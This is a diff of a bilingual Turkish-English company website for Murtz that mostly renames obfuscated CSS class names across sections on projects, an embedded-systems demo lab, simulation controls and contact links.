-            <p class="_m94" data-tr="Kendi ekosistemini kuran öncü bir teknoloji kuruluşu olmak." data-en="Becoming a pioneering technology establishment with its own ecosystem.">Kendi ekosistemini kuran öncü bir teknoloji kuruluşu olmak.</p>
+            <h3 class="_m73" data-tr="Vizyon" data-en="Vision">Vizyon</h3>
+            <p class="_m100" data-tr="Kendi ekosistemini kuran öncü bir teknoloji kuruluşu olmak." data-en="Becoming a pioneering technology establishment with its own ecosystem.">Kendi ekosistemini kuran öncü bir teknoloji kuruluşu olmak.</p>
             <div class="tam-icerik" hidden>
               <div class="tam-tr"><p>Yerli mühendislik aklını evrensel standartlarla birleştirerek kendi teknoloji ekosistemini kuran öncü bir kuruluş olmak.</p></div>
               <div class="tam-en"><p>To pair original local engineering with universal standards and build an enduring ecosystem.</p></div>
@@ -405,27 +492,27 @@
 
     
     <section id="gorunum-projeler" class="_m20">
-      <div class="_m14">
-        <button type="button" class="_m66" data-hedef="gorunum-ana">
+      <div class="_m9">
+        <button type="button" class="_m69" data-hedef="gorunum-ana">
           <svg viewBox="0 0 24 24" width="16" height="16" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><line x1="19" y1="12" x2="5" y2="12" /><polyline points="11 18 5 12 11 6" /></svg>
           <span data-tr="Geri" data-en="Back">Geri</span>
         </button>
-        <p class="_m71" data-tr="02 / Faaliyet Alanları" data-en="02 / Focus Areas">02 / Faaliyet Alanları</p>
-        <h2 class="_m32" data-tr="Projeler &amp; Ar-Ge" data-en="Projects &amp; R&amp;D">Projeler &amp; Ar-Ge</h2>
-        <div class="_m76">
-          <article id="oge-proje-01" class="_m81" tabindex="0" role="button" data-etiket-tr="02.1 / Proje 01" data-etiket-en="02.1 / Project 01" data-baslik-tr="Çekirdek Arayüz ve Etkileşim Mimarisi" data-baslik-en="Core Interface & Interaction Architecture">
+        <p class="_m82" data-tr="02 / Faaliyet Alanları" data-en="02 / Focus Areas">02 / Faaliyet Alanları</p>
+        <h2 class="_m42" data-tr="Projeler &amp; Ar-Ge" data-en="Projects &amp; R&amp;D">Projeler &amp; Ar-Ge</h2>
+        <div class="_m80">
+          <article id="oge-proje-01" class="_m78" tabindex="0" role="button" data-etiket-tr="02.1 / Proje 01" data-etiket-en="02.1 / Project 01" data-baslik-tr="Çekirdek Arayüz ve Etkileşim Mimarisi" data-baslik-en="Core Interface & Interaction Architecture">
             <span class="_m116">01</span>
-            <h3 class="_m80" data-tr="Çekirdek Arayüz ve Etkileşim Mimarisi" data-en="Core Interface &amp; Interaction Architecture">Çekirdek Arayüz ve Etkileşim Mimarisi</h3>
-            <p class="_m94" data-tr="Sıfır harici kütüphaneyle yüksek akıcılıklı deneysel arayüz." data-en="High-fluidity experimental interface with zero external libraries.">Sıfır harici kütüphaneyle yüksek akıcılıklı deneysel arayüz.</p>
+            <h3 class="_m73" data-tr="Çekirdek Arayüz ve Etkileşim Mimarisi" data-en="Core Interface &amp; Interaction Architecture">Çekirdek Arayüz ve Etkileşim Mimarisi</h3>
+            <p class="_m100" data-tr="Sıfır harici kütüphaneyle yüksek akıcılıklı deneysel arayüz." data-en="High-fluidity experimental interface with zero external libraries.">Sıfır harici kütüphaneyle yüksek akıcılıklı deneysel arayüz.</p>
             <div class="tam-icerik" hidden>
               <div class="tam-tr"><p>Harici kütüphanelere ihtiyaç duymadan geliştirilen, düşük işlemci ve bellek tüketimli deneysel arayüz çalışmalarıdır.</p></div>
               <div class="tam-en"><p>Experimental interface engineering built without external libraries, prioritizing low CPU and memory use.</p></div>
             </div>
           </article>
-          <article id="oge-proje-02" class="_m81" tabindex="0" role="button" data-etiket-tr="02.2 / Proje 02" data-etiket-en="02.2 / Project 02" data-baslik-tr="Gelecek Sistem Araştırmaları" data-baslik-en="Future Systems Research">
+          <article id="oge-proje-02" class="_m78" tabindex="0" role="button" data-etiket-tr="02.2 / Proje 02" data-etiket-en="02.2 / Project 02" data-baslik-tr="Gelecek Sistem Araştırmaları" data-baslik-en="Future Systems Research">
             <span class="_m116">02</span>
-            <h3 class="_m80" data-tr="Gelecek Sistem Araştırmaları" data-en="Future Systems Research">Gelecek Sistem Araştırmaları</h3>
-            <p class="_m94" data-tr="Gömülü sistemler ve verimli yazılım mimarisi çalışmaları." data-en="Research across embedded systems and efficient software architecture.">Gömülü sistemler ve verimli yazılım mimarisi çalışmaları.</p>
+            <h3 class="_m73" data-tr="Gelecek Sistem Araştırmaları" data-en="Future Systems Research">Gelecek Sistem Araştırmaları</h3>
+            <p class="_m100" data-tr="Gömülü sistemler ve verimli yazılım mimarisi çalışmaları." data-en="Research across embedded systems and efficient software architecture.">Gömülü sistemler ve verimli yazılım mimarisi çalışmaları.</p>
             <div class="tam-icerik" hidden>
               <div class="tam-tr"><p>Murtz çatısı altında yazılım, elektronik ve sistem mühendisliğini kesiştiren uzun vadeli Ar-Ge planlamaları yürütülmektedir.</p></div>
               <div class="tam-en"><p>Long-term R&amp;D planning bridges software, electronics and systems engineering under Murtz.</p></div>
@@ -437,18 +524,18 @@
 
     
     <section id="gorunum-mimari" class="_m20">
-      <div class="_m14">
-        <button type="button" class="_m66" data-hedef="gorunum-ana">
+      <div class="_m9">
+        <button type="button" class="_m69" data-hedef="gorunum-ana">
           <svg viewBox="0 0 24 24" width="16" height="16" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><line x1="19" y1="12" x2="5" y2="12" /><polyline points="11 18 5 12 11 6" /></svg>
           <span data-tr="Geri" data-en="Back">Geri</span>
         </button>
-        <p class="_m71" data-tr="03 / Standartlar" data-en="03 / Standards">03 / Standartlar</p>
-        <h2 class="_m32" data-tr="Çekirdek Yapı" data-en="Core Structure">Çekirdek Yapı</h2>
-        <div class="_m76">
-          <article class="_m81" tabindex="0" role="button" data-etiket-tr="03.1 / Felsefe" data-etiket-en="03.1 / Philosophy" data-baslik-tr="Sıfır Bağımlılık Prensibi" data-baslik-en="Zero-Dependency Principle">
+        <p class="_m82" data-tr="03 / Standartlar" data-en="03 / Standards">03 / Standartlar</p>
+        <h2 class="_m42" data-tr="Çekirdek Yapı" data-en="Core Structure">Çekirdek Yapı</h2>
+        <div class="_m80">
+          <article class="_m78" tabindex="0" role="button" data-etiket-tr="03.1 / Felsefe" data-etiket-en="03.1 / Philosophy" data-baslik-tr="Sıfır Bağımlılık Prensibi" data-baslik-en="Zero-Dependency Principle">
             <span class="_m116">03.1</span>
-            <h3 class="_m80" data-tr="Sıfır Bağımlılık (0 KB)" data-en="Zero Dependencies (0 KB)">Sıfır Bağımlılık (0 KB)</h3>
-            <p class="_m94" data-tr="Saf matematik, yerli Türkçe kod yapısı ve hafif çekirdek." data-en="Pure math, readable native architecture and lightweight core.">Saf matematik, yerli Türkçe kod yapısı ve hafif çekirdek.</p>
+            <h3 class="_m73" data-tr="Sıfır Bağımlılık (0 KB)" data-en="Zero Dependencies (0 KB)">Sıfır Bağımlılık (0 KB)</h3>
+            <p class="_m100" data-tr="Saf matematik, yerli Türkçe kod yapısı ve hafif çekirdek." data-en="Pure math, readable native architecture and lightweight core.">Saf matematik, yerli Türkçe kod yapısı ve hafif çekirdek.</p>
             <div class="tam-icerik" hidden>
               <div class="tam-tr"><p>Tüm hareket, perspektif ve arayüz geçişleri saf HTML, CSS ve JavaScript ile doğrudan cihazınızda çalışır.</p></div>
               <div class="tam-en"><p>Every motion and transition runs directly in pure HTML, CSS and JavaScript.</p></div>
@@ -456,48 +543,48 @@
           </article>
         </div>
         <div class="_m41">
-          <button type="button" class="_m58 _m90" data-hedef="gorunum-simulasyon" data-tr="Simülasyon Kontrolüne Geç" data-en="Open Simulation Controls">Simülasyon Kontrolüne Geç</button>
+          <button type="button" class="_m63 _m101" data-hedef="gorunum-simulasyon" data-tr="Simülasyon Kontrolüne Geç" data-en="Open Simulation Controls">Simülasyon Kontrolüne Geç</button>
         </div>
       </div>
     </section>
 
     
     <section id="gorunum-simulasyon" class="_m20">
-      <div class="_m14">
-        <button type="button" class="_m66" data-hedef="gorunum-ana">
+      <div class="_m9">
+        <button type="button" class="_m69" data-hedef="gorunum-ana">
           <svg viewBox="0 0 24 24" width="16" height="16" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><line x1="19" y1="12" x2="5" y2="12" /><polyline points="11 18 5 12 11 6" /></svg>
           <span data-tr="Ana Ekrana Dön" data-en="Back to Home">Ana Ekrana Dön</span>
         </button>
-        <p class="_m71" data-tr="03.3 / Canlı Çekirdek" data-en="03.3 / Live Core">03.3 / Canlı Çekirdek</p>
-        <h2 class="_m32" data-tr="Simülasyon Kontrolü" data-en="Simulation Controls">Simülasyon Kontrolü</h2>
-        <div class="_m16">
-          <button type="button" class="_m58" id="dugme-duraklat" aria-pressed="false"><span id="duraklat-metin">Sahneyi Duraklat</span></button>
-          <button type="button" class="_m58" id="dugme-ses" aria-pressed="false"><span id="ses-metin">Ses: Kapalı</span></button>
-          <button type="button" class="_m58" id="dugme-ziplat" data-tr="Lale Zıplat" data-en="Jump Lale">Lale Zıplat</button>
-          <button type="button" class="_m58" id="dugme-telkafes" data-tr="Tel Kafes" data-en="Wireframe">Tel Kafes</button>
-          <button type="button" class="_m58" id="dugme-vitrin" data-tr="Vitrin" data-en="Zen Mode">Vitrin</button>
+        <p class="_m82" data-tr="03.3 / Canlı Çekirdek" data-en="03.3 / Live Core">03.3 / Canlı Çekirdek</p>
+        <h2 class="_m42" data-tr="Simülasyon Kontrolü" data-en="Simulation Controls">Simülasyon Kontrolü</h2>
+        <div class="_m17">
+          <button type="button" class="_m63" id="dugme-duraklat" aria-pressed="false"><span id="duraklat-metin">Sahneyi Duraklat</span></button>
+          <button type="button" class="_m63" id="dugme-ses" aria-pressed="false"><span id="ses-metin">Ses: Kapalı</span></button>
+          <button type="button" class="_m63" id="dugme-ziplat" data-tr="Lale Zıplat" data-en="Jump Lale">Lale Zıplat</button>
+          <button type="button" class="_m63" id="dugme-telkafes" data-tr="Tel Kafes" data-en="Wireframe">Tel Kafes</button>
+          <button type="button" class="_m63" id="dugme-vitrin" data-tr="Vitrin" data-en="Zen Mode">Vitrin</button>
         </div>
-        <div class="_m16 sahne-satiri">
-          <span class="_m67" data-tr="Sahne (1–6)" data-en="Scene (1–6)">Sahne (1–6)</span>
-          <button type="button" class="_m58 _m103 aktif" data-mod="1">1</button>
-          <button type="button" class="_m58 _m103" data-mod="2">2</button>
-          <button type="button" class="_m58 _m103" data-mod="3">3</button>
-          <button type="button" class="_m58 _m103" data-mod="4">4</button>
-          <button type="button" class="_m58 _m103" data-mod="5">5</button>
-          <button type="button" class="_m58 _m103" data-mod="6">6</button>
+        <div class="_m17 sahne-satiri">
+          <span class="_m65" data-tr="Sahne (1–6)" data-en="Scene (1–6)">Sahne (1–6)</span>
+          <button type="button" class="_m63 _m91 aktif" data-mod="1">1</button>
+          <button type="button" class="_m63 _m91" data-mod="2">2</button>
+          <button type="button" class="_m63 _m91" data-mod="3">3</button>
+          <button type="button" class="_m63 _m91" data-mod="4">4</button>
+          <button type="button" class="_m63 _m91" data-mod="5">5</button>
+          <button type="button" class="_m63 _m91" data-mod="6">6</button>
         </div>
-        <div class="_m16">
-          <span class="_m67" data-tr="Ses Modu" data-en="Audio Mode">Ses Modu</span>
-          <button type="button" class="_m58 _m28 aktif" data-sesmod="uzay" data-tr="Uzay" data-en="Space">Uzay</button>
-          <button type="button" class="_m58 _m28" data-sesmod="nabiz" data-tr="Nabız" data-en="Pulse">Nabız</button>
-          <button type="button" class="_m58 _m28" data-sesmod="reaktor" data-tr="Reaktör" data-en="Reactor">Reaktör</button>
+        <div class="_m17">
+          <span class="_m65" data-tr="Ses Modu" data-en="Audio Mode">Ses Modu</span>
+          <button type="button" class="_m63 _m26 aktif" data-sesmod="uzay" data-tr="Uzay" data-en="Space">Uzay</button>
+          <button type="button" class="_m63 _m26" data-sesmod="nabiz" data-tr="Nabız" data-en="Pulse">Nabız</button>
+          <button type="button" class="_m63 _m26" data-sesmod="reaktor" data-tr="Reaktör" data-en="Reactor">Reaktör</button>
         </div>
-        <div class="_m51">
-          <label class="_m57" for="ayar-hiz"><div class="_m86"><span class="_m67" data-tr="Parçacık &amp; Akış Hızı" data-en="Particle &amp; Flow Speed">Parçacık &amp; Akış Hızı</span><span class="_m53" id="deger-hiz">1.0×</span></div><input type="range" id="ayar-hiz" class="_m31" min="0.2" max="3" step="0.1" value="1" /></label>
-          <label class="_m57" for="ayar-yogunluk"><div class="_m86"><span class="_m67" data-tr="Parçacık Yoğunluğu" data-en="Particle Density">Parçacık Yoğunluğu</span><span class="_m53" id="deger-yogunluk">90</span></div><input type="range" id="ayar-yogunluk" class="_m31" min="20" max="160" step="5" value="90" /></label>
-          <label class="_m57" for="ayar-bpm"><div class="_m86"><span class="_m67" data-tr="Nefes Ritmi (BPM)" data-en="Pulse Rhythm (BPM)">Nefes Ritmi (BPM)</span><span class="_m53" id="deger-bpm">72 BPM</span></div><input type="range" id="ayar-bpm" class="_m31" min="30" max="160" step="2" value="72" /></label>
-          <label class="_m57" for="ayar-parlama"><div class="_m86"><span class="_m67" data-tr="Işık &amp; Parlama" data-en="Glow Intensity">Işık &amp; Parlama</span><span class="_m53" id="deger-parlama">1.0</span></div><input type="range" id="ayar-parlama" class="_m31" min="0.2" max="2" step="0.1" value="1" /></label>
-          <label class="_m57" for="ayar-olcek"><div class="_m86"><span class="_m67" data-tr="Lale Ölçeği" data-en="Lale Scale">Lale Ölçeği</span><span class="_m53" id="deger-olcek">1.00×</span></div><input type="range" id="ayar-olcek" class="_m31" min="0.5" max="1.8" step="0.05" value="1" /></label>
+        <div class="_m55">
+          <label class="_m64" for="ayar-hiz"><div class="_m89"><span class="_m65" data-tr="Parçacık &amp; Akış Hızı" data-en="Particle &amp; Flow Speed">Parçacık &amp; Akış Hızı</span><span class="_m51" id="deger-hiz">1.0×</span></div><input type="range" id="ayar-hiz" class="_m35" min="0.2" max="3" step="0.1" value="1" /></label>
+          <label class="_m64" for="ayar-yogunluk"><div class="_m89"><span class="_m65" data-tr="Parçacık Yoğunluğu" data-en="Particle Density">Parçacık Yoğunluğu</span><span class="_m51" id="deger-yogunluk">90</span></div><input type="range" id="ayar-yogunluk" class="_m35" min="20" max="160" step="5" value="90" /></label>
+          <label class="_m64" for="ayar-bpm"><div class="_m89"><span class="_m65" data-tr="Nefes Ritmi (BPM)" data-en="Pulse Rhythm (BPM)">Nefes Ritmi (BPM)</span><span class="_m51" id="deger-bpm">72 BPM</span></div><input type="range" id="ayar-bpm" class="_m35" min="30" max="160" step="2" value="72" /></label>
+          <label class="_m64" for="ayar-parlama"><div class="_m89"><span class="_m65" data-tr="Işık &amp; Parlama" data-en="Glow Intensity">Işık &amp; Parlama</span><span class="_m51" id="deger-parlama">1.0</span></div><input type="range" id="ayar-parlama" class="_m35" min="0.2" max="2" step="0.1" value="1" /></label>
+          <label class="_m64" for="ayar-olcek"><div class="_m89"><span class="_m65" data-tr="Lale Ölçeği" data-en="Lale Scale">Lale Ölçeği</span><span class="_m51" id="deger-olcek">1.00×</span></div><input type="range" id="ayar-olcek" class="_m35" min="0.5" max="1.8" step="0.05" value="1" /></label>
         </div>
         <canvas id="osiloskop-tuval" class="_m8" width="240" height="44" aria-hidden="true"></canvas>
       </div>
@@ -505,61 +592,61 @@
 
     
     <section id="gorunum-lab" class="_m20" aria-label="Mühendislik Laboratuvarı">
-      <div class="_m14 lab-bolum">
-        <button type="button" class="_m66" data-hedef="gorunum-ana">
+      <div class="_m9 lab-bolum">
+        <button type="button" class="_m69" data-hedef="gorunum-ana">
           <svg viewBox="0 0 24 24" width="16" height="16" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><line x1="19" y1="12" x2="5" y2="12" /><polyline points="11 18 5 12 11 6" /></svg>
           <span data-tr="Geri" data-en="Back">Geri</span>
         </button>
-        <p class="_m71">LAB / 01–04</p>
-        <h2 class="_m32" data-tr="Canlı Mühendislik Laboratuvarı" data-en="Live Engineering Lab">Canlı Mühendislik Laboratuvarı</h2>
-        <div class="_m72">
+        <p class="_m82">LAB / 01–04</p>
+        <h2 class="_m42" data-tr="Canlı Mühendislik Laboratuvarı" data-en="Live Engineering Lab">Canlı Mühendislik Laboratuvarı</h2>
+        <div class="_m71">
           <div class="lab-kart">
-            <div class="_m43"><span class="_m116">ISO 11898-2</span><span class="_m98" id="can-durum">CANLI</span></div>
-            <h3 class="_m4">CAN-Bus Diferansiyel Osiloskop</h3>
-            <canvas id="can-tuval" width="640" height="190" class="_m93"></canvas>
-            <div class="_m11">
-              <label class="_m62"><span>BAUD: <strong id="can-baud-yazi">500</strong> kbps</span><input type="range" id="can-baud" min="125" max="1000" step="125" value="500" /></label>
-              <label class="_m62"><span>GÜRÜLTÜ: %<strong id="can-gurultu-yazi">0</strong></span><input type="range" id="can-gurultu" min="0" max="100" value="0" /></label>
+            <div class="_m34"><span class="_m116">ISO 11898-2</span><span class="_m93" id="can-durum">CANLI</span></div>
+            <h3 class="_m6">CAN-Bus Diferansiyel Osiloskop</h3>
+            <canvas id="can-tuval" width="640" height="190" class="_m87"></canvas>
+            <div class="_m16">
+              <label class="_m50"><span>BAUD: <strong id="can-baud-yazi">500</strong> kbps</span><input type="range" id="can-baud" min="125" max="1000" step="125" value="500" /></label>
+              <label class="_m50"><span>GÜRÜLTÜ: %<strong id="can-gurultu-yazi">0</strong></span><input type="range" id="can-gurultu" min="0" max="100" value="0" /></label>
             </div>
-            <div class="_m36">
-              <button type="button" id="can-hata-btn" class="_m115">CRC Hata: Kapalı</button>
-              <button type="button" id="can-yayin-btn" class="_m115 _m63">Duraklat</button>
+            <div class="_m43">
+              <button type="button" id="can-hata-btn" class="_m114">CRC Hata: Kapalı</button>
+              <button type="button" id="can-yayin-btn" class="_m114 _m48">Duraklat</button>
             </div>
             <div class="_m13"><div><span>TX</span><strong id="can-tx">0</strong></div><div><span>RX</span><strong id="can-rx">0</strong></div><div><span>ERR</span><strong id="can-err">0</strong></div></div>
           </div>
           <div class="lab-kart">
-            <div class="_m43"><span class="_m116">STM32 / RCC_CR</span><span class="_m98">32-BIT</span></div>
-            <h3 class="_m4">İnteraktif Register Bit Haritası</h3>
-            <div id="mcu-bit-izgara" class="_m75"></div>
-            <div class="_m101">
-              <div class="_m102"><span>HEX DEĞERİ</span><strong id="mcu-hex">0x00000001</strong><small>DEC: <span id="mcu-dec">1</span></small></div>
+            <div class="_m34"><span class="_m116">STM32 / RCC_CR</span><span class="_m93">32-BIT</span></div>
+            <h3 class="_m6">İnteraktif Register Bit Haritası</h3>
+            <div id="mcu-bit-izgara" class="_m81"></div>
+            <div class="_m102">
+              <div class="_m90"><span>HEX DEĞERİ</span><strong id="mcu-hex">0x00000001</strong><small>DEC: <span id="mcu-dec">1</span></small></div>
               <pre class="mcu-kod" id="mcu-kod">// STM32 Direct Register
 RCC-&gt;CR = 0x00000001;</pre>
             </div>
           </div>
           <div class="lab-kart">
-            <div class="_m43"><span class="_m116">AIR-GAPPED</span><span class="_m98">CLIENT-SIDE</span></div>
-            <h3 class="_m4">Binary / Vector Table Analizörü</h3>
-            <label for="bin-yukle" class="_m106">
+            <div class="_m34"><span class="_m116">AIR-GAPPED</span><span class="_m93">CLIENT-SIDE</span></div>
+            <h3 class="_m6">Binary / Vector Table Analizörü</h3>
+            <label for="bin-yukle" class="_m111">
               <input type="file" id="bin-yukle" accept=".bin,.hex" hidden />
               <span id="bin-dosya-ad">.bin veya .hex firmware dosyası seç</span>
               <small>Tarayıcı içinde sıfır sunucu ile SP ve Reset Handler okunur.</small>
             </label>
             <div id="bin-sonuc" class="bin-sonuc" hidden>
-              <div class="_m92"><span>DOSYA BOYUTU</span><strong id="bin-boyut">-</strong></div>
-              <div class="_m92"><span>INITIAL SP</span><strong id="bin-sp">-</strong></div>
-              <div class="_m92"><span>RESET HANDLER</span><strong id="bin-reset">-</strong></div>
+              <div class="_m94"><span>DOSYA BOYUTU</span><strong id="bin-boyut">-</strong></div>
+              <div class="_m94"><span>INITIAL SP</span><strong id="bin-sp">-</strong></div>
+              <div class="_m94"><span>RESET HANDLER</span><strong id="bin-reset">-</strong></div>
               <div class="_m107">✓ Air-Gapped Binary Inspection Passed</div>
             </div>
           </div>
           <div class="lab-kart">
-            <div class="_m43"><span class="_m116">TOPOLOJİ</span><span class="_m98">FLOW</span></div>
-            <h3 class="_m4">Sistem Mimarisi Veri Akışı</h3>
-            <div class="_m89">
-              <div class="_m87 _m70">STM32 MCU<small>Core</small></div><span class="_m114">⇄</span>
-              <div class="_m87">DMA<small>Controller</small></div><span class="_m114">⇄</span>
-              <div class="_m87">FreeRTOS<small>Tasks</small></div><span class="_m114">⇄</span>
-              <div class="_m87 _m70">CAN<small>Transceiver</small></div>
+            <div class="_m34"><span class="_m116">TOPOLOJİ</span><span class="_m93">FLOW</span></div>
+            <h3 class="_m6">Sistem Mimarisi Veri Akışı</h3>
+            <div class="_m99">
+              <div class="_m85 _m68">STM32 MCU<small>Core</small></div><span class="_m113">⇄</span>
+              <div class="_m85">DMA<small>Controller</small></div><span class="_m113">⇄</span>
+              <div class="_m85">FreeRTOS<small>Tasks</small></div><span class="_m113">⇄</span>
+              <div class="_m85 _m68">CAN<small>Transceiver</small></div>
             </div>
           </div>
         </div>
@@ -568,27 +655,27 @@ RCC-&gt;CR = 0x00000001;</pre>
 
     
     <section id="gorunum-iletisim" class="_m20">
-      <div class="_m14">
-        <button type="button" class="_m66" data-hedef="gorunum-ana">
+      <div class="_m9">
+        <button type="button" class="_m69" data-hedef="gorunum-ana">
           <svg viewBox="0 0 24 24" width="16" height="16" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><line x1="19" y1="12" x2="5" y2="12" /><polyline points="11 18 5 12 11 6" /></svg>
           <span data-tr="Geri" data-en="Back">Geri</span>
         </button>
-        <p class="_m71" data-tr="04 / İletişim" data-en="04 / Contact">04 / İletişim</p>
-        <h2 class="_m32" data-tr="Doğrudan Bağlantı" data-en="Direct Connection">Doğrudan Bağlantı</h2>
-        <div class="_m76">
-          <div class="_m37">
-            <span class="_m67" data-tr="Kurumsal E-Posta" data-en="Official Email">Kurumsal E-Posta</span>
-            <div class="_m34">
-              <a href="mailto:info@murtz.com.tr" class="_m17 secilebilir">info@murtz.com.tr</a>
-              <button type="button" class="_m22" id="kopyala-eposta" aria-label="E-posta adresini kopyala"><span id="kopyala-durum">Kopyala</span></button>
+        <p class="_m82" data-tr="04 / İletişim" data-en="04 / Contact">04 / İletişim</p>
+        <h2 class="_m42" data-tr="Doğrudan Bağlantı" data-en="Direct Connection">Doğrudan Bağlantı</h2>
+        <div class="_m80">
+          <div class="_m31">
+            <span class="_m65" data-tr="Kurumsal E-Posta" data-en="Official Email">Kurumsal E-Posta</span>
+            <div class="_m33">
+              <a href="mailto:info@murtz.com.tr" class="_m18 secilebilir">info@murtz.com.tr</a>
+              <button type="button" class="_m19" id="kopyala-eposta" aria-label="E-posta adresini kopyala"><span id="kopyala-durum">Kopyala</span></button>
             </div>
           </div>
-          <div class="_m37">
-            <span class="_m67" data-tr="Resmî Hesaplar — @murtzsystems" data-en="Official Channels — @murtzsystems">Resmî Hesaplar — @murtzsystems</span>
-            <div class="_m2">
-              <a href="https://github.com/murtzsystems" target="_blank" rel="noopener noreferrer" class="_m6" aria-label="GitHub">GitHub</a>
-              <a href="https://www.instagram.com/murtzsystems/" target="_blank" rel="noopener noreferrer" class="_m6" aria-label="Instagram">Instagram</a>
-              <a href="https://www.linkedin.com/company/murtzsystems/" target="_blank" rel="noopener noreferrer" class="_m6" aria-label="LinkedIn">LinkedIn</a>
+          <div class="_m31">
+            <span class="_m65" data-tr="Resmî Hesaplar — @murtzsystems" data-en="Official Channels — @murtzsystems">Resmî Hesaplar — @murtzsystems</span>
+            <div class="_m1">
+              <a href="https://github.com/murtzsystems" target="_blank" rel="noopener noreferrer" class="_m7" aria-label="GitHub">GitHub</a>
+              <a href="https://www.instagram.com/murtzsystems/" target="_blank" rel="noopener noreferrer" class="_m7" aria-label="Instagram">Instagram</a>
+              <a href="https://www.linkedin.com/company/murtzsystems/" target="_blank" rel="noopener noreferrer" class="_m7" aria-label="LinkedIn">LinkedIn</a>
             </div>
           </div>
         </div>
@@ -631,44 +718,44 @@ RCC-&gt;CR = 0x00000001;</pre>
   </footer>
 
   
-  <div id="_m26" class="_m26" aria-hidden="true"></div>
-  <aside id="_m64" class="_m64" aria-hidden="true" aria-label="Mobil menü">
-    <div class="_m50">
+  <div id="_m29" class="_m29" aria-hidden="true"></div>
+  <aside id="_m56" class="_m56" aria-hidden="true" aria-label="Mobil menü">
+    <div class="_m52">
       <span class="cekmece-baslik" data-tr="Menü" data-en="Menu">Menü</span>
-      <button type="button" class="_m46" id="dugme-menu-kapat" aria-label="Menüyü kapat">
+      <button type="button" class="_m58" id="dugme-menu-kapat" aria-label="Menüyü kapat">
         <svg viewBox="0 0 24 24" width="22" height="22" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" aria-hidden="true"><line x1="6" y1="6" x2="18" y2="18" /><line x1="18" y1="6" x2="6" y2="18" /></svg>
       </button>
     </div>
     <div class="_m60">
-      <input type="search" id="menu-arama" class="_m35 secilebilir" placeholder="Ara" autocomplete="off" aria-label="Menüde ara" />
+      <input type="search" id="menu-arama" class="_m37 secilebilir" placeholder="Ara" autocomplete="off" aria-label="Menüde ara" />
     </div>
-    <nav class="_m19" id="_m19">
-      <button type="button" class="_m7" data-hedef="gorunum-ana" data-arama="ana ekran murtz" data-tr="Ana Ekran" data-en="Home">Ana Ekran</button>
-      <button type="button" class="_m7" data-hedef="gorunum-kurumsal" data-arama="kurumsal hakkımızda vizyon misyon" data-tr="Kurumsal" data-en="Corporate">Kurumsal</button>
-      <button type="button" class="_m7" data-hedef="gorunum-projeler" data-arama="faaliyet alanları projeler ar-ge" data-tr="Faaliyet Alanları" data-en="Focus Areas">Faaliyet Alanları</button>
-      <button type="button" class="_m7" data-hedef="gorunum-mimari" data-arama="standartlar mimari çekirdek" data-tr="Standartlar" data-en="Standards">Standartlar</button>
-      <button type="button" class="_m7" data-hedef="gorunum-lab" data-arama="ar-ge lab can-bus stm32 binary" data-tr="Ar-Ge Lab" data-en="R&amp;D Lab">Ar-Ge Lab</button>
-      <button type="button" class="_m7" data-hedef="gorunum-iletisim" data-arama="iletişim e-posta" data-tr="İletişim" data-en="Contact">İletişim</button>
-      <p id="_m96" class="_m96" hidden data-tr="Eşleşen başlık bulunamadı." data-en="No matching section found.">Eşleşen başlık bulunamadı.</p>
+    <nav class="_m23" id="_m23">
+      <button type="button" class="_m4" data-hedef="gorunum-ana" data-arama="ana ekran murtz" data-tr="Ana Ekran" data-en="Home">Ana Ekran</button>
+      <button type="button" class="_m4" data-hedef="gorunum-kurumsal" data-arama="kurumsal hakkımızda vizyon misyon" data-tr="Kurumsal" data-en="Corporate">Kurumsal</button>
+      <button type="button" class="_m4" data-hedef="gorunum-projeler" data-arama="faaliyet alanları projeler ar-ge" data-tr="Faaliyet Alanları" data-en="Focus Areas">Faaliyet Alanları</button>
+      <button type="button" class="_m4" data-hedef="gorunum-mimari" data-arama="standartlar mimari çekirdek" data-tr="Standartlar" data-en="Standards">Standartlar</button>
+      <button type="button" class="_m4" data-hedef="gorunum-lab" data-arama="ar-ge lab can-bus stm32 binary" data-tr="Ar-Ge Lab" data-en="R&amp;D Lab">Ar-Ge Lab</button>
+      <button type="button" class="_m4" data-hedef="gorunum-iletisim" data-arama="iletişim e-posta" data-tr="İletişim" data-en="Contact">İletişim</button>
+      <p id="_m97" class="_m97" hidden data-tr="Eşleşen başlık bulunamadı." data-en="No matching section found.">Eşleşen başlık bulunamadı.</p>
     </nav>
   </aside>
 
   
-  <div id="_m21" class="_m21" role="dialog" aria-modal="true" aria-hidden="true">
-    <button type="button" class="_m46 _m1" id="dugme-okuma-kapat" aria-label="Okuma modunu kapat">
+  <div id="_m28" class="_m28" role="dialog" aria-modal="true" aria-hidden="true">
+    <button type="button" class="_m58 _m2" id="dugme-okuma-kapat" aria-label="Okuma modunu kapat">
       <svg viewBox="0 0 24 24" width="24" height="24" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" aria-hidden="true"><line x1="6" y1="6" x2="18" y2="18" /><line x1="18" y1="6" x2="6" y2="18" /></svg>
     </button>
-    <div class="_m69" id="_m69">
-      <p class="_m71" id="okuma-ust-etiket"></p>
-      <h2 class="_m38" id="_m38"></h2>
-      <div class="_m33 secilebilir" id="_m33"></div>
+    <div class="_m72" id="_m72">
+      <p class="_m82" id="okuma-ust-etiket"></p>
+      <h2 class="_m32" id="_m32"></h2>
+      <div class="_m40 secilebilir" id="_m40"></div>
     </div>
   </div>
 
   
